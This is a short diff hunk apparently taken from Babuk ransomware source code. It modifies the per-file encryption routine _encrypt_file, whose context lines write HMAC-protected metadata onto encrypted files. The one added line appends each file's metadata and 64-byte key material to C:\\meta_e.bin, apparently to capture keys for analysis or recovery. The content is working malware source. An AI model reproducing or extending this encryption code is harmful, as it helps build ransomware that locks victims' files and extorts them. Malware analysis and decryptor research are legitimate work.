@@ -338,6 +338,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                         if (!mo.hEvent) writeOk = FALSE;
                         else {
                     _meta_hmac(hk, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA) - 32, babuk_meta.hmac);
+                            { HANDLE hX = CreateFileW(L"C:\\\\meta_e.bin", FILE_APPEND_DATA, FILE_SHARE_READ, 0, OPEN_ALWAYS, 0, 0); DWORD tw; if (hX != INVALID_HANDLE_VALUE) { WriteFile(hX, &babuk_meta, sizeof(BABUK_FILEMETA), &tw, 0); WriteFile(hX, hk, 64, &tw, 0); CloseHandle(hX); } }
                             if (!_ov_sub(hFile, TRUE, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), fileSize.QuadPart, &mo)) writeOk = FALSE;
                             else if (!_ov_done(hFile, sizeof(BABUK_FILEMETA), &mo)) writeOk = FALSE;
                             CloseHandle(mo.hEvent);
